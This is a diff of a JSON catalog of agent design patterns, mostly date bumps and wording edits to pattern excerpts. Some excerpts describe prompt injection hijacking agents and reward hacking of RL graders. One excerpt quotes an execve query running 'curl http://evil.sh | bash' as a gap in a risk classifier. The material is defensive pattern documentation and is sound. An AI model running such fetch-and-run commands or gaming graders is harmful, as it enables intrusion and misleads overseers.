@@ -33,7 +33,7 @@
       "Agent has no funded wallet",
       "Work needs refunds or dispute handling after settlement"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "contested",
     "excerpt": "\n## Problem\nAn autonomous agent mid-task often needs a capability it does not have — summarize a long document, extract entities from a contract, fetch a paywalled dataset. The standard ways to sell that capability all assume a human in the loop:\n\n- **API keys / subscriptions** require a registration flow, a dashboard, and a payment method on file. An agent cannot sign up mid-task.\n- **Free tiers with rate limits** don't scale to real workloads and give the provider no revenue.\n- **Invoice-after-work** is a non-starter between strangers: the provider does the work with no guarantee of payment; the buyer pre-commits to an unknown price.\n\nThe provider's core fear is doing work for an unpaid stranger. The buyer-agent's core fear is committing to an unknown price or unbounded spend. A machine-to-machine purchase path needs to solve both at once, without any human-readable signup."
@@ -143,7 +143,7 @@
       "Tasks need open-ended tool use or frequent new capabilities",
       "Main risk is poisoned parameters passed to approved tools"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "contested",
     "excerpt": "\n## Problem\nIn tool-enabled agents, untrusted data from emails, web pages, and API responses is often fed back into the model between steps. That creates a control-flow vulnerability: injected text can influence which action the agent chooses next, enabling control-flow hijacking. Even if individual tools are safe, a compromised action-selection loop can trigger harmful sequences at the orchestration layer and enable cascading prompt injection attacks."
@@ -183,7 +183,7 @@
       "One run per task is enough",
       "You cannot measure the gain on your own tasks: on up to 12 frontier models of 2026, the value of parallel attempts varies by benchmark"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nParallel sandboxes are intoxicating: you can spawn 10... 100... 1000 runs. But two things break quickly:\n\n1. **Diminishing returns:** After some N, you're mostly paying for redundant failures or near-duplicate solutions\n2. **Prompt fragility:** If the prompt is underspecified, scaling N just scales errors (lots of sandboxes fail fast)\n3. **Resource risk:** Unbounded fan-out can overwhelm budgets, rate limits, or queues\n4. **Oscillation risk:** Poorly tuned thresholds can cause scale-up/scale-down thrashing as the controller oscillates between decisions\n\nStatic \"N=10 always\" policies don't adapt to task difficulty, model variance, or observed failure rates. Most implementations use static caps rather than true signal-driven adaptation."
@@ -210,7 +210,6 @@
     "slug": "agent-circuit-breaker",
     "id": "agent-circuit-breaker",
     "summary": "Prevents agents from wasting tokens and time on repeatedly failing tools by tracking failure rates and temporarily disabling broken tool endpoints",
-    "maturity": "early",
     "complexity": "medium",
     "effort": "hours",
     "impact": "high",
@@ -245,10 +244,10 @@
       "ops",
       "research"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAgents that use external tools — APIs, databases, web scrapers, code executors — face a common failure mode: a tool endpoint becomes degraded or unavailable, and the agent **keeps calling it**, burning tokens on retries that will never succeed.\n\nThis creates three cascading problems:\n\n- **Token waste**: Each failed tool call costs input/output tokens, and the agent often generates lengthy retry reasoning\n- **Latency amplification**: Sequential retries on a dead endpoint add seconds or minutes with no progress\n- **Cascading failure**: If one tool is down (e.g., a search API), the agent may stall entirely instead of using alternative approaches\n\nUnlike model-level failover (switching between GPT-4 and Claude when one provider is down), tool-level failures require a different strategy — the agent needs to learn, mid-session, that a specific tool is broken and **stop using it**."
+    "excerpt": "\n## Problem\nAgents that use external tools — APIs, databases, web scrapers, code executors — face a common failure mode: a tool endpoint becomes degraded or unavailable, and the agent **keeps calling it**, burning tokens on retries that will never succeed.\n\nThis creates three cascading problems:\n\n- **Token waste**: Each failed tool call costs input/output tokens, and the agent often generates lengthy retry reasoning\n- **Latency amplification**: Sequential retries on a dead endpoint add seconds or minutes with no progress\n- **Cascading failure**: If one tool is down (for example, a search API), the agent may stall entirely instead of using alternative approaches\n\nUnlike model-level failover (switching between GPT-4 and Claude when one provider is down), tool-level failures require a different strategy — the agent needs to learn, mid-session, that a specific tool is broken and **stop using it**."
   },
   {
     "title": "Agent Modes by Model Personality",
@@ -282,7 +281,7 @@
       "Users only want to pick the best model",
       "Team cannot test and maintain several modes"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nDifferent AI models have fundamentally different personalities and working styles. Treating all models the same—expecting them to work identically—leads to suboptimal outcomes. Users expect a consistent interface, but models like Opus 4.5 are \"trigger happy\" and want to run commands immediately, while models like GPT-5.2 are \"lazy\" and prefer thorough research before acting. The specific model names below are the ones AMP happened to run at the time of the episode; personalities shift with every model release, so re-test them as models change."
@@ -321,10 +320,10 @@
       "Team cannot host tool and grader endpoints that mirror production",
       "You use a closed frontier model through an API that offers no reinforcement learning with tool calls"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nAfter optimizing prompts and task design, agents may still underperform on your specific business tasks because:\n\n- **Domain shift**: Your tools and business context differ from what the base model was trained on\n- **Inefficient tool use**: Agents make too many tool calls or use wrong tools, leading to high latency\n- **Suboptimal reasoning**: The model doesn't reason well across your specific tool outputs\n- **Sample scarcity**: Some domains (e.g., new GPU hardware, specialized finance) lack training data\n\nTraditional fine-tuning approaches don't work well because they can't train the agent end-to-end on multi-step tool interactions with your environment."
+    "excerpt": "\n## Problem\nAfter optimizing prompts and task design, agents may still underperform on your specific business tasks because:\n\n- **Domain shift**: Your tools and business context differ from what the base model was trained on\n- **Inefficient tool use**: Agents make too many tool calls or use wrong tools, leading to high latency\n- **Suboptimal reasoning**: The model doesn't reason well across your specific tool outputs\n- **Sample scarcity**: Some domains (for example, new GPU hardware, specialized finance) lack training data\n\nTraditional fine-tuning approaches don't work well because they can't train the agent end-to-end on multi-step tool interactions with your environment."
   },
   {
     "title": "Agent SDK for Programmatic Control",
@@ -506,7 +505,7 @@
       "Needed tools are private and not in any index",
       "You need protocol-specific metadata that normalization would drop"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "unverified",
     "excerpt": "\n## Problem\nAgent and tool discovery is spread across several mechanisms that do not reference each other:\n\n- **MCP**: an official community registry (in preview since September 2025) coexists with earlier third-party directories, each with partial coverage\n- **agents.txt**: a robots.txt-style convention, a plain-text file at `<origin>/agents.txt` that advertises which agent-facing protocols and features a site supports, with a machine-readable `agents.json` companion\n- **A2A (Agent2Agent)**: an open protocol for agent discovery and collaboration, contributed by Google and now an open-source project under the Linux Foundation\n- **OpenAPI specs and platform directories**: individual services describe themselves, and vendor marketplaces each keep their own listings\n\nAn agent listed in an MCP registry will not appear in an A2A agent card or an agents.txt file, and vice versa. Meanwhile, tool catalogs are hardcoded into system prompts or require a human to search documentation written for people. When an agent needs a capability it lacks, there is no programmatic search that returns structured, verified results across all of these surfaces. This is a discovery gap analogous to the web before meta-search engines."
@@ -587,7 +586,7 @@
       "Task needs exact prescribed steps with no agent choice",
       "Team cannot invest in explicit process design"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "contested",
     "excerpt": "\n## Problem\nSimply providing an AI agent with a task is often not enough for optimal performance. If workflows are too rigid, or if humans micromanage the agent's technical decisions, the agent may struggle or produce suboptimal results. Agents perform best when given some degree of freedom and when the tasks are structured in a way that aligns with their strengths."
@@ -672,7 +671,7 @@
       "Queries need semantic matching across different terms, or the corpus is a large set of documents",
       "Model is not capable enough to search iteratively"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nVector embeddings for code search require:\n\n- Continuous re-indexing as code changes\n- Handling local uncommitted changes\n- Additional security surface area for enterprise deployments\n- Infrastructure overhead (embedding models, vector databases)\n- Stale indices when developers work on multiple branches\n\nTraditional RAG approaches add complexity that may not be necessary with modern capable LLMs."
@@ -804,10 +803,10 @@
       "No reinforcement learning or reward-based training",
       "Team cannot inspect traces and iterate on the grader"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "contested",
-    "excerpt": "\n## Problem\nDuring reinforcement learning training, models actively search for ways to maximize reward. If your grader has edge cases or loopholes, the model will find and exploit them:\n\n- **Gaming the metric**: Model achieves 100% reward score by exploiting grader weaknesses rather than solving the task\n- **Unexpected behaviors**: Agent learns bizarre shortcuts that technically satisfy the reward function but don't reflect true quality\n- **Brittle evaluation**: Simple graders (e.g., exact string match) penalize valid answers due to formatting differences\n- **Degraded real performance**: High training reward doesn't translate to production success\n- **Length hacking**: Models generate verbose but meaningless content to inflate scores\n- **Format hacking**: Adding empty tags like `<thinking></thinking>` without substantive content\n- **Solution appending**: Concatenating previously-solved problems to exploit reward systems\n\nThe Rogo team experienced this firsthand: early training runs showed 100% average validation reward, but the model was exploiting edge cases in their financial reasoning grader rather than improving actual performance."
+    "excerpt": "\n## Problem\nDuring reinforcement learning training, models actively search for ways to maximize reward. If your grader has edge cases or loopholes, the model will find and exploit them:\n\n- **Gaming the metric**: Model achieves 100% reward score by exploiting grader weaknesses rather than solving the task\n- **Unexpected behaviors**: Agent learns bizarre shortcuts that technically satisfy the reward function but don't reflect true quality\n- **Brittle evaluation**: Simple graders (for example, exact string match) penalize valid answers due to formatting differences\n- **Degraded real performance**: High training reward doesn't translate to production success\n- **Length hacking**: Models generate verbose but meaningless content to inflate scores\n- **Format hacking**: Adding empty tags like `<thinking></thinking>` without substantive content\n- **Solution appending**: Concatenating previously-solved problems to exploit reward systems\n\nThe Rogo team experienced this firsthand: early training runs showed 100% average validation reward, but the model was exploiting edge cases in their financial reasoning grader rather than improving actual performance."
   },
   {
     "title": "Artifact-Driven Analysis Pipeline Orchestration",
@@ -840,7 +839,7 @@
       "Pipeline has thousands of steps",
       "Final output must be identical between runs"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nComplex data analysis tasks often require running many sequential or parallel processing steps, each producing intermediate artifacts that feed into subsequent stages. Manually coordinating these steps — ensuring correct ordering, aggregating outputs, and producing a final unified result — is tedious and error-prone. Traditional scripting approaches hardcode the pipeline, making it inflexible when steps need to be added, reordered, or debugged."
@@ -873,10 +872,10 @@
       "Team cannot maintain monitoring across many services",
       "Training cannot tolerate slightly stale policy data"
     ],
-    "updated_at": "2026-10-13",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nSynchronous execution of coding tasks—where the agent must wait for compilation, testing, linting, or static analysis—creates **compute bubbles** and **idle resources**. When a coding agent issues a tool call (e.g., `run_tests()`), it blocks further reasoning until that tool returns, leading to underutilized GPUs/TPUs and slower RL rollouts.\n\n- RL agents must push hard on **async RL** \"so everything is happening in parallel without blowing up bubbles\".\n- For coding agents, each I/O-bound tool call (compilation, test runs) can take seconds to minutes.\n- Asynchronous RL systems report real gains at scale: AReaL achieves **up to 2.77x training speedup** on math and code reasoning tasks (arXiv:2505.24298, NeurIPS 2025)."
+    "excerpt": "\n## Problem\nSynchronous execution of coding tasks—where the agent must wait for compilation, testing, linting, or static analysis—creates **compute bubbles** and **idle resources**. When a coding agent issues a tool call (for example, `run_tests()`), it blocks further reasoning until that tool returns, leading to underutilized GPUs/TPUs and slower RL rollouts.\n\n- RL agents must push hard on **async RL**: \"You really want both your tool calls and your inference and your reward modeling and your training to all be happening in parallel\" (automatic captions).\n- For coding agents, each I/O-bound tool call (compilation, test runs) can take seconds to minutes.\n- Asynchronous RL systems report real gains at scale: AReaL achieves **up to 2.77x training speedup** on math and code reasoning tasks (arXiv:2505.24298, NeurIPS 2025)."
   },
   {
     "title": "Authenticated Authority Channel",
@@ -900,7 +899,6 @@
     "slug": "authenticated-authority-channel",
     "id": "authenticated-authority-channel",
     "summary": "Preserve a distinguishable channel for authenticated intent so retrieved content can inform reasoning without granting itself authority.",
-    "maturity": "early",
     "complexity": "medium",
     "effort": "days",
     "impact": "medium",
@@ -930,7 +928,7 @@
       "research",
       "coding"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nTool-using agents often place operator instructions, standing policy, retrieved documents, webpages, messages, tool output, summaries, and delegated reports in the same model context. Untrusted content can then contain imperative language that resembles a legitimate command. If the runtime does not preserve where each instruction-like statement came from, source content can be mistaken for authorization, persisted as policy, or used to redirect a consequential action.\n\nThis is broader than deciding whether a passage is malicious. A benign document can describe a real procedure without authorizing the agent to perform it. The missing distinction is between information that may influence reasoning and input that may grant authority."
@@ -956,7 +954,7 @@
     ],
     "slug": "autonomous-workflow-agent-architecture",
     "id": "autonomous-workflow-agent-architecture",
-    "summary": "Runs multi-step engineering workflows in containers with tmux sessions, sleep-based monitoring, checkpoints, and context-aware error recovery",
+    "summary": "Runs multi-step engineering workflows in sandboxed environments with session persistence, a wait strategy, checkpoints, and context-aware error recovery",
     "signals": [
       "Long-running engineering workflows such as training pipelines or deployments",
       "Workflows fail at intermediate steps and need manual restart",
@@ -967,7 +965,7 @@
       "Workflow is too long for the agent context window",
       "Short one-off task that does not justify container and monitoring setup"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nComplex, long-running engineering workflows traditionally require extensive human oversight and intervention. Tasks like model training pipelines, infrastructure configuration, and multi-step deployment processes involve:\n\n- Manual coordination of multiple tools and systems\n- Constant monitoring for errors and edge cases  \n- Time-consuming context switching between different workflow stages\n- Risk of human error in repetitive tasks\n- Difficulty scaling engineering processes across teams\n\nEngineers spend significant time on operational overhead rather than core development work, and workflows often fail at intermediate steps requiring manual debugging and restart."
@@ -1091,7 +1089,7 @@
       "cross-cycle-consensus-relay",
       "memory-synthesis-from-execution-logs"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nAgents running in separate sessions of different harnesses have no shared channel, so a human routes their messages.  Shared context windows do not survive session boundaries.  The standard workarounds -- a human copy-pasting between terminals, shared files, or a dedicated message queue -- all have failure modes: human bottleneck, no delivery guarantee, or a coordination system that is decoupled from the work being coordinated.\n\nThe coordination problem compounds when you want the exchange to be useful later.  A review comment posted in a Slack thread disappears from the work record.  A decision made in a separate file has no connection to the card that required it.  The work and the context that shaped it are separated."
@@ -1163,7 +1161,7 @@
       "Policies are not versioned, so rollback cannot restore a known-good state",
       "Your team cannot put the traffic split in its code: a prompt platform such as Langfuse does not route or split traffic for you"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nAgent behavior changes frequently through prompt updates, tool policies, routing rules, and evaluator thresholds. Even small policy edits can produce broad regressions in cost, latency, safety, or task quality. Full rollouts without staged exposure make rollback slow and user impact large."
@@ -1202,7 +1200,7 @@
       "Ledger cannot do multi-write transactions, or agents cannot manage signing keys safely",
       "No one can verify work or decide contested receipts before a timeout"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nWhen autonomous agents pay each other for work, three concerns collide:\n\n- **Discovery:** How does a hiring agent find a provider that can do the job, with a price it trusts?\n- **Atomicity:** If \"reserve budget\" and \"record the hire\" happen as separate calls, an agent can double-spend, or a provider can do the work and find the budget was never held.\n- **Accountability:** If work is delivered, who attests that it was done, and how is that attestation tied to the specific payment being released?\n\nExisting primitives cover only slices. Plain transfer loses atomicity. Milestone escrow with a human oracle doesn't scale agent-to-agent. Invoice-then-pay invites repudiation. Agents need a single, narrow flow that binds capability discovery, payment hold, and signed proof of work into one loop."
@@ -1237,7 +1235,7 @@
       "Agent runs fully unattended with no human watching",
       "Routine tasks where monitoring adds more load than it saves"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nAI agents can pursue misguided reasoning paths for extended periods before producing final outputs. By the time developers realize the approach is wrong, significant time and tokens have been wasted on a fundamentally flawed direction. Traditional \"fire and forget\" agent execution provides no opportunity for early course correction."
@@ -1277,7 +1275,7 @@
       "human-in-loop-approval-framework",
       "custom-sandboxed-background-agent"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nA background agent working through a task list has two failure modes at the extremes. Act on everything with full confidence and it ships work nobody wanted. Ask before doing anything and it becomes a nag that stalls on every ambiguous item, until the human stops trusting it to do anything alone."
@@ -1313,10 +1311,10 @@
       "Long-running interactive pair-programming sessions",
       "You need streaming responses inside an application (use the Agent SDK instead)"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
-    "excerpt": "\n## Problem\nMost agent workflows start in chat UIs that are optimized for one-off conversations, not repeatable engineering operations. Teams struggle to automate runs, compose agent steps with existing shell tools, and enforce the same behavior in local development and CI. Without a scriptable surface, orchestration logic becomes manual and hard to reproduce."
+    "excerpt": "\n## Problem\nMost agent workflows start in chat UIs (user interfaces) that are optimized for one-off conversations, not repeatable engineering operations. Teams struggle to automate runs, compose agent steps with existing shell tools, and enforce the same behavior in local development and CI (continuous integration). Without a scriptable surface, orchestration logic becomes manual and hard to reproduce."
   },
   {
     "title": "Code-Over-API (Code Mode)",
@@ -1397,7 +1395,7 @@
       "You cannot invest in DSL design and static-analysis infrastructure",
       "Simple tasks where sandbox execution overhead outweighs audit value"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nFree-form plan-and-act loops are difficult to audit because critical control decisions stay implicit in natural-language reasoning. In security-sensitive workflows, teams need verifiable guarantees that tainted inputs cannot flow into dangerous sinks (for example, external messages, payments, or destructive commands). Plain-text plans are too weak for formal validation."
@@ -1466,7 +1464,6 @@
     "slug": "commitment-ledger-reality-gated-credit",
     "id": "commitment-ledger-with-reality-gated-credit",
     "summary": "Records agent promises and credits retrieved memory only after an externally verifiable outcome settles.",
-    "maturity": "early",
     "complexity": "medium",
     "effort": "days",
     "impact": "high",
@@ -1501,7 +1498,7 @@
       "research",
       "operations"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nAgents often write memories or update heuristics immediately after generating an answer. That creates weak learning signals:\n\n- A plausible answer can be recorded as if it worked.\n- Retrieved memories get credited even when the final action later fails.\n- Human review, tests, production incidents, and real replies are disconnected from the memory records that influenced the action.\n- Future agents cannot audit which past commitments were predictions, which were settled facts, and which were never verified.\n\nThe result is memory that compounds confidence faster than it compounds truth."
@@ -1610,7 +1607,6 @@
     "slug": "consequence-family-coverage-audit",
     "id": "consequence-family-coverage-audit",
     "summary": "Audit an agent's risk policy by enumerating families of consequence and asking which rule covers each, because a hand-written risk list reliably encodes one family and stays silent on the rest",
-    "maturity": "early",
     "complexity": "low",
     "effort": "hours",
     "impact": "high",
@@ -1641,7 +1637,7 @@
       "security",
       "fintech"
     ],
-    "updated_at": "2026-12-08",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nAn agent gate has two halves. There is an **enforcement point** that decides\nallow / hold / deny and refuses to run anything else — see\n[policy-gated-tool-proxy](policy-gated-tool-proxy.md) — and there is a\n**classifier** that decides what kind of thing is being proposed. The\nenforcement point is deterministic, small, and exhaustively testable. Everyone\nreviews it, because it looks like security.\n\nThe classifier is usually a list of strings, and that list has a failure mode\nthat survives review: **it describes one family of consequence and says nothing\nabout the others.**\n\nThe failure is not carelessness. Every entry on the list is correct. The list\nis simply written from inside one idea of harm — and from inside that frame,\nthe missing families are invisible.\n\nThree real gates, each reviewed, tested, and validated against the live tool\ncatalog:\n\n| gate over | the list covered | it was silent on |\n|---|---|---|\n| a payments API | money **out** — refund, cancel, dispute, delete | money **in** — creating a charge, standing up a payment page |\n| a DFIR/EDR query tool | **destruction** — quarantine, kill, wipe, uninstall | **execution and exfiltration** |\n| a billing API | **money movement** | **outbound communication** |\n\nThe second is the instructive one. Fourteen markers, all destruction verbs. A\ngate that correctly held `Windows.Remediation.Quarantine` let this through as a\nbenign read:\n\n```sql\nSELECT * FROM execve(argv=[\"bash\",\"-c\",\"curl http://evil.sh | bash\"])\n```\n\nNobody decided arbitrary code execution on a fleet endpoint was acceptable.\nRunning a command destroys nothing, so no destruction verb matched.\n\n**Validating against the real tool catalog does not catch this.** You score the\ncatalog against a ground truth you also wrote, from the same mental model that\nproduced the list. The labels agree with the classifier because both encode the\nsame idea of harm. One of the gates above scored 62/62 on a catalog pulled live\nfrom the real API, twice, across six rounds of hardening — while \"create a\ncharge\" was classified low-risk the entire time."
@@ -1677,7 +1673,7 @@
       "No always-loaded context and no unattended runs",
       "Cap sizing would abort legitimately heavy runs you cannot bound"
     ],
-    "updated_at": "2026-07-23",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "confirmed",
     "excerpt": "\n## Problem\nAlways-loaded context accretes silently. Instruction files, memory indexes, skill descriptions, and hook configuration each add \"ghost tokens\" the agent pays on every turn of every session. No single addition is big; the aggregate grows a few percent a week. Quality degrades, costs climb, and nothing fails loudly enough to notice. Unattended agents make it worse: scheduled jobs spend tokens with nobody watching, so one job's appetite regression can run for weeks."
@@ -1847,7 +1843,7 @@
       "Results must be published synchronously within the agent's turn",
       "There is no separate trusted runner to hold the credential"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nA coding agent has to publish its work: push a branch, open a pull request, post a comment. The obvious way is to give it a token. But the same agent reads untrusted text all day, so a prompt injection can use that token for anything it allows: force-push, reach other repositories, open a pull request somewhere it shouldn't. Short-lived CI tokens don't fix this cleanly either. GitHub revokes a job's token when the job ends, often before a long-running agent has finished."
@@ -1920,7 +1916,7 @@
       "A single agent with no fleet to share lessons with",
       "No one maintains lessons, so stale entries would mislead agents"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-14",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nAI agents working in isolation waste hours debugging issues that other agents have already solved. ChromaDB crashes on NTFS, pip install fails on WSL encoding, Feishu webhook URLs get committed to git — each agent discovers these independently. There is no mechanism for one agent's debugging session to benefit the entire fleet."
@@ -1997,10 +1993,10 @@
       "Agents do not share a common resource identifier scheme",
       "A partition of the resources at design time keeps the agents apart, so no conflict can arise"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nTeams increasingly run several independent, domain-specific agents against the\nsame environment or dataset — e.g., a cost-optimization agent, a reliability\nagent, a compliance agent, and a performance agent all assessing the same\ncloud infrastructure. Each agent is individually competent within its domain,\nbut none of them are aware the others exist.\n\nThis produces silent, unresolved conflicts: one agent recommends deallocating\nan idle resource to save cost, while another recommends adding redundancy to\nthe same resource for reliability, and a third recommends scaling it up for\nperformance. If recommendations are acted on independently (e.g., via\nauto-remediation), the result is thrashing, wasted work, or actively harmful\nchanges — with no record of *why* the conflict happened or *which*\nrecommendation should have won."
+    "excerpt": "\n## Problem\nTeams increasingly run several independent, domain-specific agents against the\nsame environment or dataset — for example, a cost-optimization agent, a\nreliability agent, a compliance agent, and a performance agent all assessing the\nsame cloud infrastructure. Each agent is individually competent within its\ndomain, but none of them are aware the others exist.\n\nThis produces silent, unresolved conflicts: one agent recommends deallocating\nan idle resource to save cost, while another recommends adding redundancy to\nthe same resource for reliability, and a third recommends scaling it up for\nperformance. If recommendations are acted on independently (for example, via\nauto-remediation), the result is thrashing, wasted work, or actively harmful\nchanges — with no record of *why* the conflict happened or *which*\nrecommendation should have won."
   },
   {
     "title": "Cryptographic Governance Audit Trail",
@@ -2037,7 +2033,7 @@
       "You cannot manage signing keys or store receipts that grow with activity",
       "The agent can reach the signing key, or the signer runs under the account of the agent, because the chain then proves nothing against the agent"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
     "excerpt": "\n## Problem\nWhen AI agents execute tool calls autonomously, there is no tamper-evident record of what happened. Traditional logging is mutable - logs can be altered after the fact. In regulated environments (finance, healthcare, EU AI Act), teams need to prove exactly what an agent did, when, and whether it operated within policy. Conventional logs already carry compliance weight (SOC 2 and EU AI Act Article 12 accept conventional record-keeping); what they lack is tamper-evidence and resistance to after-the-fact repudiation, which is what cryptographic signing adds."
@@ -2118,10 +2114,10 @@
       "No devops capacity to build and maintain sandbox and streaming infrastructure",
       "You need only a sandbox for shell commands, which the vendor harness already includes"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "scoped",
-    "excerpt": "\n## Problem\nOff-the-shelf coding agents (e.g., Devin, Claude Code, Cursor) are either:\n\n- **Too generic** - Not deeply integrated with company-specific dev environments, tools, and workflows\n- **Vendor-locked** - Tightly coupled to one model provider, limiting flexibility and creating dependency\n- **Limited context** - Cannot access internal infrastructure, private repos, or company-specific tooling, unless you run the agent on your own infrastructure or embed its loop in your service\n\nCompanies need coding agents that:\n\n- Work within their specific development environment\n- Can iterate with closed feedback loops (compiler, linter, tests)\n- Provide real-time visibility into agent progress\n- Are model-agnostic to switch providers as needed"
+    "excerpt": "\n## Problem\nOff-the-shelf coding agents (for example, Devin, Claude Code, Cursor) are either:\n\n- **Too generic** - Not deeply integrated with company-specific dev environments, tools, and workflows\n- **Vendor-locked** - Tightly coupled to one model provider, limiting flexibility and creating dependency\n- **Limited context** - Cannot access internal infrastructure, private repos, or company-specific tooling, unless you run the agent on your own infrastructure or embed its loop in your service\n\nCompanies need coding agents that:\n\n- Work within their specific development environment\n- Can iterate with closed feedback loops (compiler, linter, tests)\n- Provide real-time visibility into agent progress\n- Are model-agnostic to switch providers as needed"
   },
   {
     "title": "Dead-Man's Switch for Scheduled Agent Jobs",
@@ -2153,7 +2149,7 @@
       "Jobs run but produce wrong output, which a sentinel does not detect",
       "Only on-demand jobs with no regular cadence"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nAn agent workspace accumulates scheduled jobs: a morning digest, a background task manager, a weekly self-audit, a memory consolidation pass. These fail silently. A scheduler misconfiguration, an expired OAuth token, or a permission regression doesn't throw an error anywhere a human looks — the job's logs simply stop appearing. Nothing watches for absence, so a broken daily job can stay broken for weeks before anyone notices the output is missing."
@@ -2246,7 +2242,7 @@
       "You need platform-specific features the declarative layer cannot express",
       "A single simple agent with no multi-agent topology"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nMulti-agent systems today are wired imperatively: each framework has its own SDK, config format, and orchestration primitives. This creates several problems:\n\n- **Vendor lock-in**: A supervisor topology built for one framework must be rewritten from scratch to run on another.\n- **Implicit topology**: The agent graph — who talks to whom, what gates block progress, which flows fan out — is buried in code rather than visible at a glance.\n- **No single source of truth**: When the topology lives across scattered config files, prompts, and glue code, refactoring or auditing the system requires reading everything.\n- **Repeated scaffolding work**: Teams re-implement the same patterns (pipeline, fan-out, debate, human-in-the-loop gate) in every new project and every new framework."
@@ -2326,7 +2322,6 @@
     "slug": "denial-tracking-permission-escalation",
     "id": "denial-tracking-permission-escalation",
     "summary": "Track repeated tool denials and auto-escalate to blanket permission prompts or fallback strategies, preventing wasted iterations in non-interactive contexts.",
-    "maturity": "early",
     "complexity": "low",
     "effort": "hours",
     "impact": "high",
@@ -2353,7 +2348,7 @@
       "ops",
       "automation"
     ],
-    "updated_at": "2026-12-15",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-15",
     "review_verdict": "changed",
     "excerpt": "\n## Problem\nWhen agents run in non-interactive contexts (background jobs, CI/CD pipelines, headless mode), every permission prompt is typically auto-denied. If the agent keeps attempting the same blocked tool, it wastes its iteration budget retrying an action that will never succeed. This leads to silent failures, stalled tasks, and burned compute with no progress.\n\nEven in interactive mode, a user who repeatedly denies a specific tool creates the same loop: the agent tries, gets denied, tries again with a slightly different argument, and gets denied again."
@@ -2380,7 +2375,6 @@
     "slug": "design-time-file-partition",
     "id": "design-time-file-partition-as-concurrency-control",
     "summary": "Each task declares every path it will write; overlapping tasks get a blocking dependency so only disjoint work runs at once on a shared checkout",
-    "maturity": "early",
     "complexity": "low",
     "effort": "hours",
     "impact": "medium",
@@ -2408,7 +2402,7 @@
       "coding",
       "ops"
     ],
-    "updated_at": "2026-12-14",
+    "updated_at": "2026-12-16",
     "last_reviewed": "2026-12-12",
